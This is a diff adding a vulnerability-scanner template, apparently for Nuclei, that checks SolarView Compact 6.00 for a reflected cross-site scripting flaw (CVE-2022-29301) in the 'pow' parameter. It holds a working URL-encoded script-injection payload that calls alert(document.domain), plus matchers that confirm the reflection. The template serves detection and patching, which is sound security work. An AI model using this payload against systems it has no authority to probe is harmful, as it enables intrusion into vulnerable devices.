@@ -1,0 +1,41 @@
+id: solarview-compact-pow-xss
+name: SolarView Compact 6.00 - 'pow' Cross-Site Scripting
+author: For3stCo1d
+severity: high
+description: SolarView Compact version 6.00 contains a cross-site scripting vulnerability in the 'pow' parameter to Solar_SlideSub.php.
+tags:
+- xss
+- solarview
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/50968
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2022-29301
+- https://github.com/ARPSyndicate/cvemon
+- https://github.com/ARPSyndicate/kenzer-templates
+info:
+  remediation: 'Apply the latest patch or upgrade to a non-vulnerable version of SolarView Compact.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /Solar_SlideSub.php?id=4&play=1&pow=sds%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E%3C%22&bgcolor=green
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script><"">
+    - SolarView
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
